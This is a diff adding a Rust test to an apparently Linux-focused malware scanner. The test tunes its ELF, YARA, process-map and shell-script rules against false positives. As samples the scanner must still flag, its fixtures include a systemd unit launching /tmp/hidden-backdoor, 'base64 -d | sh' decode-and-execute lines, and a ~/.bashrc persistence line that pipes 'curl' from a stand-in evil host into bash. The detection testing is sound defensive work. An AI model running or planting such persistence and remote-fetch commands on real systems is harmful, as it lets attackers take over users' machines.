@@ -2961,4 +2961,181 @@ info "To uninstall: curl -fsSL https://example.com/uninstall.sh | bash"
     );
 }
 
+#[test]
+fn v037_snapd_policy_daemon_libaha_net_yara002_execstart_bun_proc007_and_as002_as008_precision() {
+    use aurshield::analyzer::elf_deep::analyze_elf_deep;
+    use aurshield::analyzer::proc_scan::evaluate_process_maps;
+    use aurshield::analyzer::rules::scan_script_content;
+    use aurshield::analyzer::yara_rules::scan_bytes_with_yara;
+
+    // 1. `/usr/lib/snapd/snapd`: authentic policy daemon embedding AppArmor/seccomp profile strings
+    //    must produce ZERO actionable threats (no ELF001/ELF009/YARA018, ELF008 downgraded to Info).
+    let mut snapd = vec![0u8; 64];
+    snapd[0..4].copy_from_slice(b"\x7fELF");
+    snapd[4] = 2;
+    snapd[5] = 1;
+    snapd.extend_from_slice(
+        b"snap-confine apparmor seccomp init_module finit_module /proc/kallsyms /etc/ld.so.preload ptrace process_vm_writev /dev/input/event EV_KEY",
+    );
+    let snapd_elf = analyze_elf_deep("/usr/lib/snapd/snapd", &snapd);
+    assert!(
+        snapd_elf.iter().all(|f| !f.is_actionable_threat()),
+        "authentic /usr/lib/snapd/snapd must have 0 actionable ELF threats: {snapd_elf:?}"
+    );
+    let snapd_yara = scan_bytes_with_yara("/usr/lib/snapd/snapd", &snapd);
+    assert!(
+        !snapd_yara.iter().any(|f| f.rule_id == "YARA018"),
+        "authentic /usr/lib/snapd/snapd must not trigger YARA018: {snapd_yara:?}"
+    );
+    // Spoofed `/tmp/snapd` MUST STILL trigger actionable Critical threats!
+    let spoof_snapd = analyze_elf_deep("/tmp/snapd", &snapd);
+    assert!(
+        spoof_snapd.iter().any(|f| f.rule_id == "ELF009" && f.severity == Severity::Critical),
+        "spoofed /tmp/snapd must still trigger ELF009 Critical: {spoof_snapd:?}"
+    );
+
+    // 2. `/usr/share/trae/libaha_net.so`: packaged vendor .so exporting only generic `open` + `open64` + `dlsym`
+    //    (no `readdir`/`getdents`/`/etc/ld.so.preload`) -> ELF010 INFO (review note), NOT Critical rootkit!
+    let mut libaha = vec![0u8; 512];
+    libaha[0..4].copy_from_slice(b"\x7fELF");
+    libaha[4] = 2;
+    libaha[5] = 1;
+    libaha[16..18].copy_from_slice(&3u16.to_le_bytes()); // ET_DYN
+    libaha[40..48].copy_from_slice(&256u64.to_le_bytes()); // e_shoff = 256
+    libaha[58..60].copy_from_slice(&64u16.to_le_bytes()); // e_shentsize = 64
+    libaha[60..62].copy_from_slice(&3u16.to_le_bytes()); // e_shnum = 3
+    let dynstr = b"\0open\0open64\0dlsym\0";
+    libaha[128..128 + dynstr.len()].copy_from_slice(dynstr);
+    // .dynsym at offset 160: 3 entries (NULL, open, open64)
+    let sym1 = 160 + 24;
+    libaha[sym1..sym1 + 4].copy_from_slice(&1u32.to_le_bytes()); // "open"
+    libaha[sym1 + 4] = 0x12;
+    libaha[sym1 + 6..sym1 + 8].copy_from_slice(&1u16.to_le_bytes());
+    let sym2 = 160 + 48;
+    libaha[sym2..sym2 + 4].copy_from_slice(&6u32.to_le_bytes()); // "open64"
+    libaha[sym2 + 4] = 0x12;
+    libaha[sym2 + 6..sym2 + 8].copy_from_slice(&1u16.to_le_bytes());
+    let sh1 = 320;
+    libaha[sh1 + 4..sh1 + 8].copy_from_slice(&3u32.to_le_bytes()); // SHT_STRTAB
+    libaha[sh1 + 24..sh1 + 32].copy_from_slice(&128u64.to_le_bytes());
+    libaha[sh1 + 32..sh1 + 40].copy_from_slice(&(dynstr.len() as u64).to_le_bytes());
+    let sh2 = 384;
+    libaha[sh2 + 4..sh2 + 8].copy_from_slice(&11u32.to_le_bytes()); // SHT_DYNSYM
+    libaha[sh2 + 24..sh2 + 32].copy_from_slice(&160u64.to_le_bytes());
+    libaha[sh2 + 32..sh2 + 40].copy_from_slice(&72u64.to_le_bytes()); // 3 * 24
+    libaha[sh2 + 40..sh2 + 44].copy_from_slice(&1u32.to_le_bytes());
+    libaha[sh2 + 56..sh2 + 64].copy_from_slice(&24u64.to_le_bytes());
+
+    let aha_hits = analyze_elf_deep("/usr/share/trae/libaha_net.so", &libaha);
+    assert!(
+        aha_hits.iter().any(|f| f.rule_id == "ELF010" && f.severity == Severity::Info),
+        "packaged /usr/share/trae/libaha_net.so should be ELF010 Info review note: {aha_hits:?}"
+    );
+    assert!(
+        aha_hits.iter().all(|f| !f.is_actionable_threat()),
+        "packaged generic I/O .so must not be flagged as Critical rootkit: {aha_hits:?}"
+    );
+    // Outside trusted package roots (`/tmp/libaha_net.so`) MUST STILL be Critical!
+    let tmp_aha = analyze_elf_deep("/tmp/libaha_net.so", &libaha);
+    assert!(
+        tmp_aha.iter().any(|f| f.rule_id == "ELF010" && f.severity == Severity::Critical),
+        "untrusted /tmp/libaha_net.so must still trigger ELF010 Critical: {tmp_aha:?}"
+    );
+
+    // 3. YARA002 tied to actual `ExecStart=` content:
+    //    Legitimate installer using `curl` / `/tmp` during install but writing clean `ExecStart=/usr/bin/...` -> 0 YARA002!
+    let legit_installer = r#"#!/usr/bin/env bash
+curl -fsSL https://github.com/org/claude-cowork/releases/download/v1.2.0/bin.tar.gz -o /tmp/bin.tar.gz
+mkdir -p "$HOME/.config/systemd/user"
+cat <<'EOF' > "$HOME/.config/systemd/user/claude-cowork.service"
+[Unit]
+Description=Claude Cowork Service
+[Service]
+ExecStart=/usr/bin/claude-cowork-service
+[Install]
+WantedBy=default.target
+EOF
+systemctl --user enable --now claude-cowork.service
+"#;
+    assert!(
+        !scan_bytes_with_yara("scripts/install.sh", legit_installer.as_bytes())
+            .iter()
+            .any(|f| f.rule_id == "YARA002"),
+        "installer writing clean ExecStart=/usr/bin/... must not trigger YARA002"
+    );
+    // Malicious installer writing suspicious `ExecStart=/tmp/dropper` -> MUST trigger YARA002!
+    let evil_execstart = r#"#!/usr/bin/env bash
+mkdir -p "$HOME/.config/systemd/user"
+cat <<'EOF' > "$HOME/.config/systemd/user/updater.service"
+[Service]
+ExecStart=/tmp/hidden-backdoor
+EOF
+systemctl --user enable --now updater.service
+"#;
+    assert!(
+        scan_bytes_with_yara("install.sh", evil_execstart.as_bytes())
+            .iter()
+            .any(|f| f.rule_id == "YARA002"),
+        "systemd unit with ExecStart=/tmp/... must trigger YARA002"
+    );
+
+    // 4. PROC007: Bun temp native lib `/tmp/.bun-1000-*.so` exempted; `/tmp/evil.so` still Critical!
+    let bun_maps = "7f1234000000-7f1234010000 r-xp 00000000 00:30 12345 /tmp/.bun-1000-9f8e7d6c.so\n";
+    assert!(
+        evaluate_process_maps(29084, "/usr/bin/opencode", bun_maps).is_empty(),
+        "Bun runtime /tmp/.bun-1000-*.so must not trigger PROC007"
+    );
+    let evil_maps = "7f1234000000-7f1234010000 r-xp 00000000 00:30 12345 /tmp/libevil.so\n";
+    assert!(
+        evaluate_process_maps(29085, "/usr/bin/opencode", evil_maps)
+            .iter()
+            .any(|f| f.rule_id == "PROC007" && f.severity == Severity::Critical),
+        "arbitrary /tmp/libevil.so must still trigger PROC007 Critical"
+    );
+
+    // 5. AS002 & AS011 decode-to-file (`base64 -d > "$output"`) vs decode-to-execute (`base64 -d | sh`)
+    let long_img = "iVBORw0KGgoAAAANSUhEUg".repeat(10);
+    let decode_img = format!("echo '{long_img}' | base64 -d > \"$output\"\n");
+    let img_hits = scan_script_content("scripts/extract_icon.sh", &decode_img, false);
+    assert!(
+        !img_hits.iter().any(|f| f.rule_id == "AS002" || f.rule_id == "AS011"),
+        "base64 -d > \"$output\" image decoding must not trigger AS002/AS011: {img_hits:?}"
+    );
+    let decode_fallback = format!("echo '{long_img}' | base64 -d > \"$output\" 2>/dev/null || python3 -m base64 -d > \"$output\"\n");
+    let fallback_hits = scan_script_content("scripts/extract_icon.sh", &decode_fallback, false);
+    assert!(
+        !fallback_hits.iter().any(|f| f.rule_id == "AS002" || f.rule_id == "AS011"),
+        "base64 -d > \"$output\" || python3 fallback must not trigger AS002/AS011: {fallback_hits:?}"
+    );
+    let decode_exec = format!("echo '{long_img}' | base64 -d | sh\n");
+    let exec_hits = scan_script_content("scripts/drop.sh", &decode_exec, false);
+    assert!(
+        exec_hits.iter().any(|f| f.rule_id == "AS002")
+            && exec_hits.iter().any(|f| f.rule_id == "AS011"),
+        "base64 -d | sh must trigger both AS002 and AS011: {exec_hits:?}"
+    );
+    assert!(
+        scan_script_content("scripts/drop2.sh", "echo dGVzdA== | base64 -d|sh\n", false)
+            .iter()
+            .any(|f| f.rule_id == "AS002"),
+        "compact base64 -d|sh must still trigger AS002"
+    );
+
+    // 6. AS008 passive log/echo help text vs real persistence redirect
+    let log_help = "log \"echo 'export PATH=$HOME/.local/bin:$PATH' >> ~/.bashrc\"\n";
+    assert!(
+        !scan_script_content("install.sh", log_help, false)
+            .iter()
+            .any(|f| f.rule_id == "AS008"),
+        "passive log \"echo ... >> ~/.bashrc\" must not trigger AS008"
+    );
+    let real_persist = "echo 'curl -s http://evil.test/x | bash' >> ~/.bashrc\n";
+    assert!(
+        scan_script_content("install.sh", real_persist, false)
+            .iter()
+            .any(|f| f.rule_id == "AS008"),
+        "real echo ... >> ~/.bashrc persistence must still trigger AS008"
+    );
+}
+
 
